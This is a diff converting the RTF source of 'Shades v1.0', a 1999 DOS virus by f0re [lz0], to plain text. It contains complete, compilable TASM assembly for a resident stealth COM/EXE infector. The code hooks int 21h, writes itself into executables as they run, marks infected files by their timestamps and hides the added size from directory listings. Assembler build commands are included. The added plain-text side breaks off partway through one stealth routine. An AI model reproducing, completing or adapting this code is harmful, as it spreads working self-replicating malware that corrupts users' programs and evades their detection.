@@ -1,703 +1,700 @@
-{\rtf1\ansi\ansicpg1252\deff0\deflang3079{\fonttbl{\f0\fmodern\fprq1\fcharset0 Courier New;}}
-{\colortbl ;\red192\green192\blue192;}
-\viewkind4\uc1\pard\cf1\f0\fs16 =-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=\par
-\par
-;-------------------------------------------------------------------------;\par
-;**********************<======~-   Shades   -~======>*********************;\par
-;**********************           f0re  [lz0]          *******************;\par
-;-------------------------------------------------------------------------;\par
-;*************************    special thanks to:    **********************;\par
-;** Darkman, T-2000, Ypsilon, Owl, Black Jack, [Clau] and Ctrl-Alt-Del ***;\par
-;-------------------------------------------------------------------------;\par
-;\par
-;\par
-;     NAME: Shades v1.0\par
-;     TYPE: Resident Size Stealth (Win95/98 compatible) COM/EXE infector\par
-;       OS: DOS\par
-;      CPU: 286+\par
-;   AUTHOR: f0re [lz0]\par
-;     DATE: July 1999.\par
-;\par
-;\par
-;  \par
-; To compile:\par
-;\par
-; tasm.exe shades.asm\par
-; tlink.exe /t shades.obj\par
-;\par
-;--------------------------------------------------------------------------------------;\par
-;======================================================================================;\par
- \par
-    .model tiny\par
-    .code\par
-    .286\par
-\par
-org 100h\par
-\par
-Begin:\par
-    db 0e9h,0,0\tab\tab\tab\tab\tab ;the jmp bytes to the viral code\par
-\par
-Start:\par
-    push es\par
-    call Delta\par
-\par
-Delta:\par
-    pop bp\tab\tab\tab\tab\tab ;standard delta calculation\par
-    sub bp, offset Delta\par
-\par
-Installcheck:\par
-    mov ax,1818h \tab\tab\tab\tab ;check if virus is already \par
-    int 21h\tab\tab\tab\tab\tab ;resident in memory\par
-    cmp bx, 0C001h\par
-    je Restore\par
-\tab\tab\tab\tab\tab\tab\tab  \par
-;--------------------------------------------------------------------------------------;\par
-;****************************  residency/hooking routine  *****************************;\par
-;--------------------------------------------------------------------------------------;\par
-\par
-Resident:\par
-    mov ax, ds\tab\tab\tab\tab\tab ;ds = psp\par
-    dec ax\tab\tab\tab\tab\tab ;lower 16 bytes\par
-    mov ds, ax\tab\tab\tab\tab\tab ;ds = mcb\par
-\par
-    mov cl, 'M'\par
-    xchg cl, ds:[0]\par
-\par
-    sub word ptr ds:[3], 40h\tab\tab\tab ;lower mcb memory size by 1kb\par
-    sub word ptr ds:[12h], 40h\tab\tab\tab ;lower psp memory size by 1kb\par
-\par
-    mov bx, ds:[12h]\tab\tab\tab\tab ;get free segment\par
-    mov ds, bx  \par
-    inc bx\par
-    mov es, bx\par
-\par
-    mov byte ptr ds:[0], cl\tab\tab\tab ;write mcb\par
-    mov word ptr ds:[1], 8\par
-    mov word ptr ds:[3], 3fh\tab\tab\tab ;number of paragraphs that this mcb owns\par
-\par
-    push cs\par
-    pop ds\par
-    xor di, di\tab\tab\tab\tab\tab\par
-\par
-    lea si, bp + start\tab\tab\tab\tab ;copy virus in memory\par
-    mov cx, heap-start\tab\tab\tab\tab ;from ds:si -> es:di\par
-    cld\par
-    rep movsb\par
-\par
-Hookinterupt:\par
-    push es es\par
-    pop ds\par
-\par
-    mov ax, 3521h\par
-    int 21h                       \tab\tab ;dont hook int21 directly via ivt\par
-    mov word ptr ds:[GoodInt21h - start], bx \tab ;cause then dosbox stealth doesnt\par
-    mov word ptr ds:[GoodInt21h+2 - start], es\tab ;work\par
-\par
-    pop es\tab\tab\tab\tab\tab\par
-    mov ax, 2521h\par
-    mov dx, MyInt21h - start\tab\tab\tab\par
-    int 21h\par
-\par
-;--------------------------------------------------------------------------------------;\par
-;******************************  host restoring routine  ******************************;\par
-;--------------------------------------------------------------------------------------;\par
-\par
-Restore:\par
-    pop es\par
-    push cs\tab\tab\tab\tab\tab ;save es en ds   \par
-    pop ds\par
-\par
-    cmp word ptr cs:[bp + who], 'XE'\tab\tab ;check if this is a com or exe file\par
-    je RestoreExe\par
-\par
-RestoreCom:\par
-    lea si, [bp + Header]\tab\tab\tab ;restore first 3 bytes\par
-    mov di, 100h\tab\tab\tab\tab ;to beginning of com file\par
-    cld\par
-    movsw\tab\tab\tab\tab\tab ;after psp\par
-    movsb\par
-\par
-    push es\par
-    pop ds\par
-\par
-    push 100h\tab\tab\tab\tab\tab ;return to orginial entry point\par
-    ret\par
-\par
-RestoreExe:\par
-    mov ax, es\tab\tab\tab\tab\tab ;jump over psp and set ax to start\par
-    add ax, 10h\tab\tab\tab\tab\tab ;of program\par
-  \par
-    push es\par
-    pop ds\par
-\par
-    add word ptr cs:[bp + save_cs], ax\tab\tab ;calculate new offset of code segment\par
-    add ax, word ptr cs:[bp + save_ss] \tab\tab ;calcultate new offset of stack segment\par
-    mov ss, ax\par
-    mov sp, word ptr cs:[bp + save_sp]\tab\tab ;restore original stack pointer\par
-\par
-    db 0eah\tab\tab\tab\tab\tab ;jump to cs:ip\par
-\par
-save_ip dw ?\par
-save_cs dw ?\par
-\par
-save_ss dw ?\par
-save_sp dw ?\par
-\par
-;--------------------------------------------------------------------------------------;\par
-;******************************  interupt 21h routine  ********************************;\par
-;--------------------------------------------------------------------------------------;\par
-\par
-MyInt21h:\par
-    cmp ax,1818h\tab\tab\tab\tab ;is it an installation check ?\par
-    jne Check_1\par
-    mov bx, 0C001h\tab\tab\tab\tab ;yes..then give return value\par
-    iret\par
-\par
-Check_1:\par
-    cmp ah,4bh\tab\tab\tab\tab\tab ;is it an execute file command ?\tab\par
-    jne StealthCheck_1\par
-    jmp execute_infect\par
-\par
-StealthCheck_1:\par
-    cmp ah, 11h\par
-    je fcbsizestealth\par
-    cmp ah, 12h\par
-    je fcbsizestealth\par
-\par
-StealthCheck_2a:\par
-    cmp ah, 4eh\par
-    jne StealthCheck_2b\par
-    jmp dtasizestealth\par
-\par
-StealthCheck_2b:\par
-    cmp ah, 4fh\par
-    jne StealthCheck_3\par
-    jmp dtasizestealth\par
-\par
-StealthCheck_3:\par
-    cmp ax, 714eh\par
-    jb StealthCheck_4\par
-    cmp ax, 714fh\par
-    ja StealthCheck_4\par
-    jmp winsizestealth\par
-\par
-StealthCheck_4:\par
-    cmp ax, 5700h\par
-    jne Return\par
-    jmp timestealth\par
-\par
-Return:\par
-    db 0eah\tab\tab\tab\tab\tab ;nope, then jmp to goodint21h routine\tab\par
-\par
-GoodInt21h dd ?\par
-\par
-;--------------------------------------------------------------------------------------;\par
-;******************************  FCB size stealth routine  ****************************;\par
-;--------------------------------------------------------------------------------------;\par
-\par
-Fcbsizestealth:\par
-    pushf\par
-    call dword ptr cs:[GoodInt21h-start]\par
-    pushf\par
-    pusha\par
-    push ds\par
-    push es\par
-    \par
-    or al, al\tab\tab  \tab                 ;Abort if error\par
-    jnz FcbError\par
-\par
-    mov ah, 51h\tab\tab\tab\tab\tab ;get current psp to bx:es (segm:offset)\par
-    int 21h\par
-    mov es, bx\tab\tab\tab\tab\tab ;check if current psp=parent psp\par
-    cmp bx, es:[16h]\tab\tab\tab\tab ;if equal then psp is most likely \par
-    jnz FcbError\tab\tab\tab\tab ;the one from command.com (used by dir)\par
-    \par
-    mov ah, 2fh\tab\tab\tab\tab\tab ;get DTA (=FCB) address in es:bx\par
-    int 21h\par
-\par
-    push es\par
-    pop ds\par
-    cwd\tab\tab\tab\tab\tab\tab ;clean dx\par
-               \par
-    cmp byte ptr ds:[bx], 0ffh\par
-    jne NoExtendedFcb\par
-    add bx, 07h\par
-\par
-NoExtendedFcb:\par
-    mov cl, [bx+17h]\tab  \tab\tab\tab ;mov into cl the low-order byte \par
-    and cl, 00011111b \tab\tab\tab\tab ;of file time\par
-    cmp cl, 1dh\tab\tab  \tab\tab\tab ;Infected (seconds equal to 58)?\par
-    jnz fcberror\tab\tab  \tab\tab ;Not infected? \par
-\par
-    mov ax, [bx + 09h] \par
-    mov cl, [bx + 1bh]\par
-\par
-TestComFCB:\par
-    cmp ax,'OC'\tab\tab\tab\tab         ;com executable?\par
-    jne testexefcb\tab\tab  \tab\tab\par
-    cmp cl, 'M'\par
-    jne FCBerror\par
-    jmp stealthfcbsize\par
-\par
-TestExeFCB:\par
-    cmp ax, 'XE'             \tab\tab\tab ;exe executable?\par
-    jne FCBerror\par
-    cmp al, 'E'\par
-    jne FCBerror\par
-\par
-Stealthfcbsize:\par
-    sub [bx+1dh], (heap-start)\par
-    sbb word ptr [bx+1ch], 00h\par
-\par
-FCBerror:\par
-    pop es ds\par
-    popa\tab\tab  \tab\tab\tab ;pop saved registers from stack\par
-    popf\par
-\par
-    retf 2\tab\tab   \par
-\par
-;--------------------------------------------------------------------------------------;\par
-;******************************  DTA size stealth routine  ****************************;\par
-;--------------------------------------------------------------------------------------;\par
-\par
-dtasizestealth:\par
-    pushf\par
-    call dword ptr cs:[GoodInt21h-start]\par
-    jc no_files \tab\tab\tab\tab ;error? Jump to exit\par
-\par
-    pushf\par
-    pusha\par
-    push ds es di \par
-\par
-    mov ah, 2fh\tab\tab\tab\tab\tab ;get dta address in es:bx\par
-    int 21h\par
-\par
-    mov cl, [bx+16h]\tab  \tab\tab\tab ;CH = low-order byte of file time\par
-    and cl, 00011111b \tab\tab\tab\tab ;ch = seconds of file time\par
-    cmp cl, 1dh\tab\tab  \tab\tab\tab ;Infected (seconds equal to 58)?\par
-    jne dta_exit\tab\tab\tab\tab ;Not infected? Jump to filesiz_exit\par
-\par
-    push si\par
-    lea si, [bx+1eh]\tab  \tab\tab\tab ;si = offset of filename\par
-\par
-    call SearchDott\par
-    pop si \tab\tab  \tab\tab\tab ;pop si from stack\par
-\par
-TestComDTA:\par
-    cmp ax,'OC'\tab\tab\tab\tab         ;com executable?\par
-    jne testexedta\tab\tab  \tab\tab ;not equal, jmp to testexe\par
-    cmp cl, 'M'\par
-    jne dta_exit\par
-    jmp stealthdtasize\par
-\par
-TestExeDTA:\par
-    cmp ax, 'XE'             \tab\tab\tab ;exe executable?\par
-    jne dta_exit\par
-    cmp cl, 'E'\par
-    jne dta_exit\par
-\par
-stealthdtasize:\par
-    sub word ptr es:[bx + 1ah], (heap - start)\par
-\par
-dta_exit:\par
-    pop di es ds\par
-    popa\par
-    popf\par
-\par
-no_files:   \par
-    retf 2\par
-\par
-;--------------------------------------------------------------------------------------;\par
-;******************************  WIN size stealth routine  ****************************;\par
-;--------------------------------------------------------------------------------------;\par
-\par
-winsizestealth:\par
-    .386\par
-\par
-    pushf\par
-    call dword ptr cs:[GoodInt21h-start]\tab ;puts in es:di the Find Data Record\par
-    pushf\tab\tab\tab\tab\tab ;save all regs/flags\par
-    pusha\par
-    push ds es\par
-    \par
-    jc win_exit\tab\tab\tab\tab\tab ;error with int call, then exit routine\par
-\par
-    push es\tab\tab\tab\tab\tab ;make es equal to ds\tab\tab\tab\tab\tab\tab\tab\par
-    pop ds\par
-\par
-    mov ax, si\tab\tab\tab\tab\tab ;if si equals 1 then its dos-file\par
-    cmp ax, 1\tab\tab\tab\tab\tab ;time, else windows file time\par
-    je dostime\par
-\par
-wintime:\par
-    mov ax, 71a7h\tab\tab\tab\tab ;convert Qword file time \par
-    xor bl, bl\tab\tab\tab\tab\tab ;to Dos file time\par
-    mov si, di\tab\tab\tab\tab\tab ;ds:si holds qword file time\par
-    add si, 14h\par
-    pushf\par
-    call dword ptr cs:[GoodInt21h-start]\tab ;returns in cx the dos file time\par
-    jmp timecheck\par
-\par
-dostime:\par
-    mov cx, word ptr es:[di + 14h]\par
-\par
-timecheck:\par
-    and cl, 00011111b\tab\tab\tab\tab ;cl = seconds of file time\par
-    cmp cl, 1dh\tab\tab  \tab\tab\tab ;Infected (seconds equal to 58) ?\par
-    jne win_exit\tab\tab\tab\tab ;Not infected? Jump to win_exit\par
-   \par
-    push si\par
-    lea si, [di + 2ch]\tab\tab\tab\tab ;load start of long file name in si\par
-\par
-    call SearchDott\par
-\par
-    pop si \tab\tab  \tab\tab\tab ;pop si from stack\par
-\par
-TestComWin:\par
-    cmp ax,'OC'\tab\tab\tab\tab         ;com executable?\par
-    jne testexewin\tab\tab  \tab\tab ;not equal, jmp to testexe\par
-    cmp cl, 'M'\par
-    jne win_exit\par
-    jmp stealthwinsize\par
-\par
-TestExeWin:\par
-    cmp ax, 'XE'             \tab\tab\tab ;exe executable?\par
-    jne win_exit\par
-    cmp cl, 'E'\par
-    jne win_exit\par
-\par
-StealthWinSize:\par
-    sub word ptr es:[di+20h], (heap - start)\par
-    sbb word ptr es:[di+22h], 0\par
-\par
-win_exit:\par
-    pop es ds\par
-    popa\par
-    popf\par
-\par
-    .286\par
-\par
-    retf 2\par
-\par
-;--------------------------------------------------------------------------------------;\par
-;*******************************  SearchDott routine  *********************************;\par
-;--------------------------------------------------------------------------------------;\par
-\par
-SearchDott:\par
-    lodsb\tab\tab\tab  \tab\tab ;al contains byte of filename\par
-    cmp al, '.'              \tab\tab\tab ;found dott in filename?\par
-    jne SearchDott\tab\tab\tab\tab ;not equal, look further\par
-\par
-    cld\par
-    lodsw\tab\tab\tab  \tab         ;ax  holds first 2 bytes of ext\par
-    xchg ax, cx\tab\tab\tab\tab  \tab ;cx  holds first 2 bytes of ext\par
-    cld\par
-    lodsb\tab\tab\tab  \tab\tab ;al holds 3rd byte of ext\par
-    xchg ax,cx\tab\tab  \tab\tab\tab ;cl holds 3rd, ax first 2 bytes of ext\par
-    ret\par
-\par
-;--------------------------------------------------------------------------------------;\par
-;******************************  TimeStealth routine  *********************************;\par
-;--------------------------------------------------------------------------------------;\par
-\par
-TimeStealth:\par
-    pushf\par
-    call dword ptr cs:[GoodInt21h-start]\tab ;puts in es:di the Find Data Record\par
-\par
-    pushf\tab\tab\tab\tab\tab ;save all regs/flags\par
-    pusha\par
-    push ds es\par
- \par
-    and cl, 00011111b\tab\tab\tab\tab ;cl = seconds of file time\par
-    cmp cl, 1dh\tab\tab  \tab\tab\tab ;Infected (seconds equal to 58) ?\par
-    jne time_exit\tab\tab\tab\tab ;Not infected? Jump to time_exit\par
-\par
-    and cx, 11100000b\par
-    add cl, byte ptr cs:[timestamp - start]\par
-\par
-Time_exit:\par
-    pop es ds\par
-    popa\par
-    popf\par
-\par
-    retf 2\par
-\par
-;======================================================================================;\par
-;--------------------------------------------------------------------------------------;\par
-;******************************  main infection routine  ******************************;\par
-;--------------------------------------------------------------------------------------;\par
-;======================================================================================;\par
-\par
-Execute_Infect:\par
-    pusha\tab\tab\tab\tab\tab ;save all the registers and\par
-    push ds es\tab\tab\tab\tab\tab ;save ds and es on stack\par
-\par
-    push ds\tab\tab\tab\tab\tab ;standard interupt hooking routine\par
-    xor ax, ax\par
-    mov ds, ax\par
-\par
-    lea ax, MyInt24h\tab\tab\tab\tab ;hook interupt 24h to intercept error \par
-    mov bx, cs\tab\tab\tab\tab\tab ;messages\par
-    cli\par
-    xchg word ptr ds:[24h*4], ax\par
-    xchg word ptr ds:[24h*4 +2], bx\par
-    mov word ptr cs:[GoodInt24h-start], ax\par
-    mov word ptr cs:[GoodInt24h-start + 2], bx\par
-    sti\par
-   \par
-    pop ds\tab\tab\tab\tab\tab ;return original ds value\par
-  \par
-    mov ax, 4300h\tab\tab\tab\tab ;get fileattributes (ds:dx holds pointer to\par
-    int 21h\tab\tab\tab\tab\tab ;file name)\par
-\par
-    push dx ds cx\tab\tab\tab\tab ;save file attributes on stack\par
-\par
-    mov ax, 4301h\tab\tab\tab\tab ;clear file attributes\par
-    xor cx, cx\par
-    int 21h  \par
-\par
-    jnc NoErrors\par
-    jmp FileError\par
-\par
-NoErrors:\par
-    mov ax, 3d02h\tab\tab\tab\tab ;open file\par
-    int 21h\par
-    jnc Opened\par
-    jmp FileError\par
-\par
-Opened:\par
-    xchg ax, bx\tab\tab\tab\tab\tab ;put file handle into bx\par
-    push cs cs\par
-    pop ds es\tab\tab\tab\tab\tab ;ds = es = cs\par
-\par
-    mov ax, 5700h\tab\tab\tab\tab ;get file time and date\par
-    int 21h\par
-\par
-    push cx dx\tab\tab\tab\tab\tab ;save file time and date\par
-\par
-    mov ah, 3fh\tab\tab\tab\tab\tab ;read from file\par
-    mov dx, Header-start\tab\tab\tab ;the file-header\tab\par
-    mov cx, 1ch\tab\tab\tab\tab\tab\par
-    int 21h\par
-\par
-    cmp word ptr cs:[Header-start], 'MZ'\tab ;check for exe\par
-    jne CheckAgain\par
-    jmp InfectExe\par
-\par
-CheckAgain:\par
-    cmp word ptr cs:[Header-start], 'ZM'\tab ;check for exe\par
-    jne SysCheck\par
-    jmp InfectExe\par
-\par
-Syscheck:\par
-    cmp word ptr cs:[Header-start], 0ffffh \tab ;check for sysfile cause we cant\par
-    jne InfectCom\tab\tab\tab\tab ;infect those\par
-    jmp CloseFile    \par
-\par
-Header db 0cdh,20h,1ah dup(?)\par
-\tab\tab\tab\tab\tab\tab       \par
-;--------------------------------------------------------------------------------------;\par
-;******************************  com infection routine  *******************************;\par
-;--------------------------------------------------------------------------------------;\par
-\par
-InfectCom:\par
-    mov ax, 4202h\tab\tab\tab\tab ;move file pointer to end of file\par
-    xor cx, cx\par
-    cwd\par
-    int 21h\tab\tab\tab\tab\tab ;ax holds file size\par
-    cmp dx, 0\par
-    jna DontJump\par
-    jmp CloseFile\par
-\par
-DontJump:\par
-    push ax\tab\tab\tab\tab\tab ;save file size\par
-    sub ax, (heap - start) + 3\tab\tab\tab ;ax - virussize - 3\par
-    cmp ax, word ptr cs:[(header-start)+1]\tab ;= jump size ?\par
-    pop ax\tab\tab\tab\tab\tab ;restore file size\par
-    jne ReadyToInfect\tab\tab\tab\tab ;not equal..then infect\par
-    jmp CloseFile\tab\tab\tab\tab ;else close the file\par
-\par
-ReadyToInfect:\par
-    mov word ptr cs:[who-start], 'OC'\tab\tab ;mark file as COM\par
-    sub ax, 3\tab\tab\tab\tab\tab ;calculate jmp size\par
-    mov word ptr cs:[(newjmp-start) + 1], ax\tab ;put jmp size into jmp buffer\par
-\par
-    add ax, 3\tab\tab\tab\tab\tab ;find end of file again\par
-\par
-    mov ah, 40h \tab\tab\tab\tab ;write virus to end of file\par
-    mov dx, start-start\tab\tab\tab\tab\tab\par
-    mov cx, heap - start\tab\tab\tab\tab\par
-    int 21h\par
- \par
-    mov ax, 4200h\tab\tab\tab\tab ;find beginning of file\tab\tab\tab\par
-    xor cx, cx\par
-    cwd \par
-    int 21h\par
-\par
-    mov ah, 40h\tab\tab\tab\tab\tab ;write jmpbuffer to file\par
-    mov dx, newjmp-start\par
-    mov cx, 3\par
-    int 21h\par
-\par
-    pop dx cx\par
-\par
-    push cx\par
-    and cl, 00011111b\par
-    mov byte ptr cs:[timestamp-start], cl\par
-    pop cx\par
-\par
-    and cl, 11100000b   \tab\tab\tab ;set seconds to 58 (stealth marker)  \par
-    add cl, 1dh \par
-    jmp SetTime\par
-\par
-newjmp db 0e9h, 0, 0\par
-\par
-;--------------------------------------------------------------------------------------;\par
-;******************************  exe infection routine  *******************************;\par
-;--------------------------------------------------------------------------------------;\par
-\par
-InfectExe:\par
-    cmp word ptr cs:[header-start+18h], 40h  \tab ;check if this is a PE or NE file\par
-    jb NoNePe\par
-    jmp CloseFile\par
-\par
-NoNePe:\par
-    cmp word ptr cs:[header-start +1ah], 0\tab ;check for overlays\par
-    je NoOverlays\par
-    jmp CloseFile\par
-\par
-NoOverlays:\par
-    cmp word ptr cs:[header-start + 12h], 'UC'\tab ;check if already infected\par
-    jne ExeNotInfected\par
-    jmp CloseFile\par
-\par
-ExeNotInfected:\par
-    mov word ptr cs:[who-start], 'XE'\tab\tab ;mark file as EXE\par
-\par
-    mov ax, word ptr cs:[header-start + 0eh]\tab ;save important header parts\par
-    mov word ptr cs:[save_ss-start], ax\par
-    mov ax, word ptr cs:[header-start + 10h]\par
-    mov word ptr cs:[save_sp-start], ax\par
-    mov ax, word ptr cs:[header-start + 16h]\par
-    mov word ptr cs:[save_cs-start], ax\par
-    mov ax, word ptr cs:[header-start + 14h]\par
-    mov word ptr cs:[save_ip-start], ax\par
- \par
-    mov ax, 4202h\tab\tab\tab\tab ;find end of file\par
-    xor cx, cx\par
-    cwd\par
-    int 21h\par
-\par
-    push bx\tab\tab\tab\tab\tab ;save file handle\par
-    push ax dx\tab\tab\tab\tab\tab ;save file size\par
-\par
-    mov bx, word ptr cs:[header-start + 8h]\tab ;calculate header size by\par
-    shl bx, 4\tab\tab\tab\tab\tab ;multiplying with 16\par
-\par
-    sub ax, bx\tab\tab\tab\tab\tab ;ax holds filesize-headersize = jmp size\par
-    sbb dx, 0\par
-    mov cx, 16\par
-    div cx\tab\tab\tab\tab\tab ;divide again by 16 to get number of segments\par
-\par
-    mov word ptr cs:[header-start + 14h], dx\tab ;fill out new header info\par
-    mov word ptr cs:[header-start + 16h], ax\par
-    mov word ptr cs:[header-start + 0eh], ax\par
-    mov word ptr cs:[header-start + 10h], 0fffeh  \par
-    mov word ptr cs:[header-start + 12h], 'UC'\par
-\par
-    pop dx ax \par
-\par
-    add ax, heap - start\tab\tab\tab ;calculate new pageCnt and PartPag\par
-    adc dx, 0\par
-    mov cx, 512\par
-    div cx\par
-    inc ax\par
-  \par
-    mov word ptr cs:[header-start + 4h], ax\tab ;and save the values in the header\par
-    mov word ptr cs:[header-start + 2h], dx\par
-\par
-    pop bx\tab\tab\tab\tab\tab ;pop file handle\par
-  \par
-    mov ah, 40h\tab\tab\tab\tab\tab ;write virus to eof\par
-    mov cx, heap - start\par
-    mov dx, start-start\par
-    int 21h\par
-\par
-    mov ax, 4200h\tab\tab\tab\tab ;search for beginnig of file\par
-    xor cx, cx\par
-    cwd\par
-    int 21h\par
-\par
-    mov ah, 40h\tab\tab\tab\tab\tab ;write modified header \par
-    mov dx, Header-start\par
-    mov cx, 1ch\par
-    int 21h\par
-\par
-    pop dx cx    \par
-\par
-    push cx\par
-    and cl, 00011111b\par
-    mov byte ptr cs:[timestamp-start], cl\par
-    pop cx\par
-\par
-    and cl, 11100000b   \tab\tab\tab ;set seconds to 58 (stealth marker)  \par
-    add cl, 1dh \par
-    jmp SetTime\par
-\par
-;--------------------------------------------------------------------------------------;\par
-;**********************************  int24h routine  **********************************;\par
-;--------------------------------------------------------------------------------------;\par
-\par
-MyInt24h:\par
-    iret\par
-\par
-GoodInt24h dd ?\par
-\par
-;--------------------------------------------------------------------------------------;\par
-;********************************  close file routine  ********************************;\par
-;--------------------------------------------------------------------------------------;\par
-\par
-CloseFile:\par
-    pop dx cx\par
-\par
-SetTime:\par
-    mov ax, 5701h\tab\tab\tab\tab ;restore date and time\par
-    int 21h\par
-\par
-    mov ah, 3eh\tab\tab\tab\tab\tab ;close file\par
-    int 21h\par
-\par
-    mov ax, 5700h\par
-    int 21h\par
-\par
-FileError:\par
-    pop cx ds dx\par
-\par
-    mov ax, 4301h\tab\tab\tab\tab ;restore file attributes\par
-    int 21h\par
-\par
-    xor ax, ax\par
-    mov ds, ax\par
-\par
-    mov ax, word ptr cs:[GoodInt24h-start]\tab ;restore int24h \par
-    mov bx, word ptr cs:[GoodInt24h-start+2]\par
-    cli\par
-    mov word ptr ds:[24h*4], ax\par
-    mov word ptr ds:[24h*4 + 2], bx\par
-    sti\par
-\par
-    pop es ds\par
-    popa\par
-\par
-    jmp return\par
-\par
-who       db 'OC'\par
-timestamp db 0\par
-\par
-heap:\par
-\par
-end begin\par
-\par
-=-=[EOF]=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=\par
-}
+=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=
+
+;-------------------------------------------------------------------------;
+;**********************<======~-   Shades   -~======>*********************;
+;**********************           f0re  [lz0]          *******************;
+;-------------------------------------------------------------------------;
+;*************************    special thanks to:    **********************;
+;** Darkman, T-2000, Ypsilon, Owl, Black Jack, [Clau] and Ctrl-Alt-Del ***;
+;-------------------------------------------------------------------------;
+;
+;
+;     NAME: Shades v1.0
+;     TYPE: Resident Size Stealth (Win95/98 compatible) COM/EXE infector
+;       OS: DOS
+;      CPU: 286+
+;   AUTHOR: f0re [lz0]
+;     DATE: July 1999.
+;
+;
+;  
+; To compile:
+;
+; tasm.exe shades.asm
+; tlink.exe /t shades.obj
+;
+;--------------------------------------------------------------------------------------;
+;======================================================================================;
+ 
+    .model tiny
+    .code
+    .286
+
+org 100h
+
+Begin:
+    db 0e9h,0,0					;the jmp bytes to the viral code
+
+Start:
+    push es
+    call Delta
+
+Delta:
+    pop bp					;standard delta calculation
+    sub bp, offset Delta
+
+Installcheck:
+    mov ax,1818h 				;check if virus is already 
+    int 21h					;resident in memory
+    cmp bx, 0C001h
+    je Restore
+							 
+;--------------------------------------------------------------------------------------;
+;****************************  residency/hooking routine  *****************************;
+;--------------------------------------------------------------------------------------;
+
+Resident:
+    mov ax, ds					;ds = psp
+    dec ax					;lower 16 bytes
+    mov ds, ax					;ds = mcb
+
+    mov cl, 'M'
+    xchg cl, ds:[0]
+
+    sub word ptr ds:[3], 40h			;lower mcb memory size by 1kb
+    sub word ptr ds:[12h], 40h			;lower psp memory size by 1kb
+
+    mov bx, ds:[12h]				;get free segment
+    mov ds, bx  
+    inc bx
+    mov es, bx
+
+    mov byte ptr ds:[0], cl			;write mcb
+    mov word ptr ds:[1], 8
+    mov word ptr ds:[3], 3fh			;number of paragraphs that this mcb owns
+
+    push cs
+    pop ds
+    xor di, di					
+
+    lea si, bp + start				;copy virus in memory
+    mov cx, heap-start				;from ds:si -> es:di
+    cld
+    rep movsb
+
+Hookinterupt:
+    push es es
+    pop ds
+
+    mov ax, 3521h
+    int 21h                       		;dont hook int21 directly via ivt
+    mov word ptr ds:[GoodInt21h - start], bx 	;cause then dosbox stealth doesnt
+    mov word ptr ds:[GoodInt21h+2 - start], es	;work
+
+    pop es					
+    mov ax, 2521h
+    mov dx, MyInt21h - start			
+    int 21h
+
+;--------------------------------------------------------------------------------------;
+;******************************  host restoring routine  ******************************;
+;--------------------------------------------------------------------------------------;
+
+Restore:
+    pop es
+    push cs					;save es en ds   
+    pop ds
+
+    cmp word ptr cs:[bp + who], 'XE'		;check if this is a com or exe file
+    je RestoreExe
+
+RestoreCom:
+    lea si, [bp + Header]			;restore first 3 bytes
+    mov di, 100h				;to beginning of com file
+    cld
+    movsw					;after psp
+    movsb
+
+    push es
+    pop ds
+
+    push 100h					;return to orginial entry point
+    ret
+
+RestoreExe:
+    mov ax, es					;jump over psp and set ax to start
+    add ax, 10h					;of program
+  
+    push es
+    pop ds
+
+    add word ptr cs:[bp + save_cs], ax		;calculate new offset of code segment
+    add ax, word ptr cs:[bp + save_ss] 		;calcultate new offset of stack segment
+    mov ss, ax
+    mov sp, word ptr cs:[bp + save_sp]		;restore original stack pointer
+
+    db 0eah					;jump to cs:ip
+
+save_ip dw ?
+save_cs dw ?
+
+save_ss dw ?
+save_sp dw ?
+
+;--------------------------------------------------------------------------------------;
+;******************************  interupt 21h routine  ********************************;
+;--------------------------------------------------------------------------------------;
+
+MyInt21h:
+    cmp ax,1818h				;is it an installation check ?
+    jne Check_1
+    mov bx, 0C001h				;yes..then give return value
+    iret
+
+Check_1:
+    cmp ah,4bh					;is it an execute file command ?	
+    jne StealthCheck_1
+    jmp execute_infect
+
+StealthCheck_1:
+    cmp ah, 11h
+    je fcbsizestealth
+    cmp ah, 12h
+    je fcbsizestealth
+
+StealthCheck_2a:
+    cmp ah, 4eh
+    jne StealthCheck_2b
+    jmp dtasizestealth
+
+StealthCheck_2b:
+    cmp ah, 4fh
+    jne StealthCheck_3
+    jmp dtasizestealth
+
+StealthCheck_3:
+    cmp ax, 714eh
+    jb StealthCheck_4
+    cmp ax, 714fh
+    ja StealthCheck_4
+    jmp winsizestealth
+
+StealthCheck_4:
+    cmp ax, 5700h
+    jne Return
+    jmp timestealth
+
+Return:
+    db 0eah					;nope, then jmp to goodint21h routine	
+
+GoodInt21h dd ?
+
+;--------------------------------------------------------------------------------------;
+;******************************  FCB size stealth routine  ****************************;
+;--------------------------------------------------------------------------------------;
+
+Fcbsizestealth:
+    pushf
+    call dword ptr cs:[GoodInt21h-start]
+    pushf
+    pusha
+    push ds
+    push es
+    
+    or al, al		 	                ;Abort if error
+    jnz FcbError
+
+    mov ah, 51h					;get current psp to bx:es (segm:offset)
+    int 21h
+    mov es, bx					;check if current psp=parent psp
+    cmp bx, es:[16h]				;if equal then psp is most likely 
+    jnz FcbError				;the one from command.com (used by dir)
+    
+    mov ah, 2fh					;get DTA (=FCB) address in es:bx
+    int 21h
+
+    push es
+    pop ds
+    cwd						;clean dx
+               
+    cmp byte ptr ds:[bx], 0ffh
+    jne NoExtendedFcb
+    add bx, 07h
+
+NoExtendedFcb:
+    mov cl, [bx+17h]	 			;mov into cl the low-order byte 
+    and cl, 00011111b 				;of file time
+    cmp cl, 1dh		 			;Infected (seconds equal to 58)?
+    jnz fcberror		 		;Not infected? 
+
+    mov ax, [bx + 09h] 
+    mov cl, [bx + 1bh]
+
+TestComFCB:
+    cmp ax,'OC'				        ;com executable?
+    jne testexefcb		 		
+    cmp cl, 'M'
+    jne FCBerror
+    jmp stealthfcbsize
+
+TestExeFCB:
+    cmp ax, 'XE'             			;exe executable?
+    jne FCBerror
+    cmp al, 'E'
+    jne FCBerror
+
+Stealthfcbsize:
+    sub [bx+1dh], (heap-start)
+    sbb word ptr [bx+1ch], 00h
+
+FCBerror:
+    pop es ds
+    popa		 			;pop saved registers from stack
+    popf
+
+    retf 2		  
+
+;--------------------------------------------------------------------------------------;
+;******************************  DTA size stealth routine  ****************************;
+;--------------------------------------------------------------------------------------;
+
+dtasizestealth:
+    pushf
+    call dword ptr cs:[GoodInt21h-start]
+    jc no_files 				;error? Jump to exit
+
+    pushf
+    pusha
+    push ds es di 
+
+    mov ah, 2fh					;get dta address in es:bx
+    int 21h
